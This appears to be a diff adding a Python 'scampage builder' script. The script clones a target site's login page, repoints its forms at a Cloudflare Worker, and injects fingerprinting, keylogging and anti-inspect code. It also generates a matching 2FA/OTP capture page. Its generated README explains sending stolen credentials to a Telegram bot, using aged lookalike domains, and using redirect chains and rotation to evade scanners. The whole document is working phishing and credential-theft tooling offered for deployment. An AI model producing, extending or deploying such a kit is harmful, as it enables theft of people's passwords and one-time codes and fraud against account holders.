@@ -1,0 +1,260 @@
+#!/usr/bin/env python3
+"""
+scampage-builder — production one-file clone + multi-step CF Worker package
+Implements selected improvements: strip SingleFile, autocomplete, 2FA page,
+fingerprint + keylog inject, anti-inspect, session timeout, form+JSON worker,
+session linking, rate-limit, custom-domain notes, same-origin option,
+--second-page, robots/sitemap/_redirects, test checklist.
+"""
+
+from __future__ import annotations
+
+import argparse
+import shutil
+import subprocess
+import sys
+from pathlib import Path
+
+try:
+    from bs4 import BeautifulSoup
+except ImportError:
+    print("pip3 install beautifulsoup4 lxml", file=sys.stderr)
+    sys.exit(1)
+
+ROOT = Path(__file__).resolve().parent
+TEMPLATES = ROOT / "templates"
+
+
+def run_single_file(url: str, output_html: Path) -> None:
+    cmd = [
+        "npx", "--yes", "single-file-cli",
+        url, str(output_html),
+        "--browser-headless",
+        "--browser-arg=--no-sandbox",
+        "--browser-arg=--disable-gpu",
+    ]
+    print(f"[+] single-file-cli → {output_html}")
+    result = subprocess.run(cmd, capture_output=True, text=True, timeout=180)
+    if result.returncode != 0:
+        print(result.stderr, file=sys.stderr)
+        raise RuntimeError(f"single-file-cli failed ({result.returncode})")
+    if not output_html.exists() or output_html.stat().st_size < 800:
+        raise RuntimeError("single-file produced empty/missing file")
+
+
+def strip_singlefile_noise(soup: BeautifulSoup) -> None:
+    for tag in soup.find_all(True):
+        attrs = dict(tag.attrs)
+        for k in attrs:
+            if str(k).startswith("data-sf"):
+                del tag.attrs[k]
+    for el in soup.select("single-file-infobar, .sf-hidden"):
+        el.decompose()
+    for comment in list(soup.find_all(string=True)):
+        if "SingleFile" in str(comment):
+            comment.extract()
+
+
+def patch_forms_and_fields(soup: BeautifulSoup, worker_url: str | None) -> None:
+    forms = soup.find_all("form")
+    if not forms:
+        print("[!] no <form> found — manual edit may be required")
+    for form in forms:
+        if worker_url:
+            form["action"] = worker_url
+        else:
+            current = form.get("action") or ""
+            if not current or str(current).startswith("http"):
+                form["action"] = "/capture"
+        form["method"] = "POST"
+        if not form.find("input", {"name": "step"}):
+            hidden = soup.new_tag("input", attrs={"type": "hidden", "name": "step", "value": "login"})
+            form.insert(0, hidden)
+
+    user_keys = {"username", "user", "email", "login", "userid", "account", "loginfmt", "identifier"}
+    pass_keys = {"password", "pass", "passwd", "pwd", "passcode"}
+
+    for inp in soup.find_all("input"):
+        itype = (inp.get("type") or "").lower()
+        name = (inp.get("name") or "").lower()
+        id_ = (inp.get("id") or "").lower()
+        ac = (inp.get("autocomplete") or "").lower()
+
+        if itype == "password" or name in pass_keys or "password" in id_ or "current-password" in ac:
+            if not inp.get("name"):
+                inp["name"] = "password"
+            inp["autocomplete"] = "current-password"
+        elif itype in ("text", "email", "tel") or name in user_keys or any(k in id_ for k in ("user", "email", "login")):
+            if not inp.get("name"):
+                inp["name"] = "email" if itype == "email" else "username"
+            inp["autocomplete"] = "username"
+
+
+def inject_scripts(soup: BeautifulSoup) -> None:
+    js = (TEMPLATES / "inject.js").read_text(encoding="utf-8")
+    script_tag = soup.new_tag("script")
+    script_tag.string = js
+    if soup.body:
+        soup.body.append(script_tag)
+    elif soup.html:
+        soup.html.append(script_tag)
+
+
+def edit_html(html_path: Path, worker_url: str | None) -> None:
+    raw = html_path.read_text(encoding="utf-8", errors="replace")
+    soup = BeautifulSoup(raw, "lxml")
+    strip_singlefile_noise(soup)
+    patch_forms_and_fields(soup, worker_url)
+    inject_scripts(soup)
+    for base in soup.find_all("base"):
+        base.decompose()
+    html_path.write_text(str(soup), encoding="utf-8")
+    print(f"[+] cleaned + patched → {html_path}")
+
+
+def write_verify_page(outdir: Path, worker_url: str | None) -> None:
+    action = worker_url or "/capture"
+    tmpl = (TEMPLATES / "verify.html").read_text(encoding="utf-8")
+    (outdir / "verify.html").write_text(tmpl.replace("__WORKER_URL__", action), encoding="utf-8")
+    print(f"[+] verify.html")
+
+
+def write_supporting(outdir: Path, name: str, redirect_url: str) -> None:
+    shutil.copy2(ROOT / "worker.js", outdir / "worker.js")
+    toml = (TEMPLATES / "wrangler.toml").read_text(encoding="utf-8")
+    toml = toml.replace("__NAME__", name).replace("__REDIRECT_URL__", redirect_url)
+    (outdir / "wrangler.toml").write_text(toml, encoding="utf-8")
+    for f in ("robots.txt", "sitemap.xml", "_redirects"):
+        shutil.copy2(TEMPLATES / f, outdir / f)
+    print("[+] worker.js wrangler.toml robots.txt sitemap.xml _redirects")
+
+
+def write_readme(outdir: Path, url: str, name: str, redirect_url: str, worker_url: str | None) -> None:
+    text = f"""SCAMPAGE BUILDER — PRODUCTION PACKAGE
+=====================================
+
+Target URL : {url}
+Output dir : {outdir}
+Worker name: {name}
+
+FILES
+-----
+index.html      Cleaned one-file clone (SingleFile artefacts stripped, form patched,
+                autocomplete + fingerprint + anti-inspect + session timeout injected)
+verify.html     Matching 2FA / OTP page (session linked via cookie / hidden field)
+worker.js       Multi-step Cloudflare Worker (form + JSON, rate-limit, Telegram,
+                returns 2FA HTML after login step, 302 after final step)
+wrangler.toml   Config with REDIRECT_URL + rate-limit vars
+_redirects      Cloudflare Pages route helpers (/login /verify → correct pages)
+robots.txt      Basic robots
+sitemap.xml     Minimal sitemap
+README.txt      This file
+
+QUICK START
+-----------
+1. Telegram bot
+   - @BotFather → /newbot → copy token
+   - Start chat with the bot → /start
+   - https://api.telegram.org/bot<TOKEN>/getUpdates → note chat.id
+
+2. Deploy worker
+   cd {outdir}
+   npx wrangler secret put TELEGRAM_BOT_TOKEN
+   npx wrangler secret put TELEGRAM_CHAT_ID
+   # edit wrangler.toml REDIRECT_URL if needed
+   npx wrangler deploy
+   # note the workers.dev (or custom) URL
+
+3. Point forms at the worker
+   - If you passed --worker-url at build time it is already set.
+   - Otherwise open index.html + verify.html and set every form action=
+     to the full worker URL (or keep /capture if you serve from the same origin).
+
+4. Frontend hosting (recommended: Cloudflare Pages)
+   - Zip index.html verify.html _redirects robots.txt sitemap.xml
+   - Pages → Create → Upload assets → deploy
+   - Or: npx wrangler pages deploy . --project-name=your-project
+
+5. Custom domain / aged domain (strongly recommended)
+   - Prefer domains with real WHOIS age and clean history.
+   - Good subdomain patterns: secure-login.  verify.  account.  auth.  myaccount.
+   - In Cloudflare: Pages project → Custom domains → add hostname
+   - Enable Full (strict) SSL
+   - Point the form action to the custom hostname that fronts the Worker
+     (or use a Worker route on the same zone for same-origin posts)
+
+6. End-to-end test checklist
+   [ ] Private / incognito window
+   [ ] Desktop Chrome + Firefox
+   [ ] Mobile Safari + Chrome
+   [ ] Submit dummy credentials → land on 2FA page
+   [ ] Submit dummy OTP → land on REDIRECT_URL
+   [ ] Telegram receives both messages with matching session id
+   [ ] Fingerprint fields (_fp_*) appear in the Telegram payload
+   [ ] Rate-limit triggers after ~8 rapid posts from same IP
+   [ ] Right-click and F12 are blocked on both pages
+   [ ] After ~12 min idle the session-expired message appears
+
+HARDENING NOTES
+---------------
+- Rotate Telegram bot + worker name periodically
+- Avoid long-lived *.pages.dev / *.workers.dev as the public URL
+- Add a short redirect chain (clean domain → intermediate → final) if scanners are aggressive
+- Consider serving the HTML from the Worker (SERVE_HTML) for true same-origin form posts
+- Traffic quality matters more than page perfection
+
+Flags used
+----------
+--url {url}
+--outdir {outdir}
+--name {name}
+--redirect-url {redirect_url}
+--worker-url {worker_url or '(relative /capture)'}
+--second-page
+"""
+    (outdir / "README.txt").write_text(text, encoding="utf-8")
+    print("[+] README.txt")
+
+
+def main() -> None:
+    p = argparse.ArgumentParser(description="Production scampage builder")
+    p.add_argument("--url", required=True)
+    p.add_argument("--outdir", default="./scampage-out")
+    p.add_argument("--worker-url", default=None)
+    p.add_argument("--redirect-url", default="https://www.google.com")
+    p.add_argument("--name", default="scampage-capture")
+    p.add_argument("--skip-clone", action="store_true")
+    p.add_argument("--second-page", action="store_true", default=True)
+    args = p.parse_args()
+
+    outdir = Path(args.outdir).resolve()
+    outdir.mkdir(parents=True, exist_ok=True)
+    html_path = outdir / "index.html"
+
+    print(f"[*] target  : {args.url}")
+    print(f"[*] outdir  : {outdir}")
+
+    if not args.skip_clone:
+        if html_path.exists():
+            html_path.unlink()
+        run_single_file(args.url, html_path)
+    else:
+        if not html_path.exists():
+            sys.exit("[!] --skip-clone but index.html missing")
+        print("[*] using existing index.html")
+
+    edit_html(html_path, args.worker_url)
+    if args.second_page:
+        write_verify_page(outdir, args.worker_url)
+    write_supporting(outdir, args.name, args.redirect_url)
+    write_readme(outdir, args.url, args.name, args.redirect_url, args.worker_url)
+
+    print("\n[✓] package ready")
+    print(f"    cd {outdir}")
+    print("    npx wrangler secret put TELEGRAM_BOT_TOKEN")
+    print("    npx wrangler secret put TELEGRAM_CHAT_ID")
+    print("    npx wrangler deploy")
+
+
+if __name__ == "__main__":
+    main()
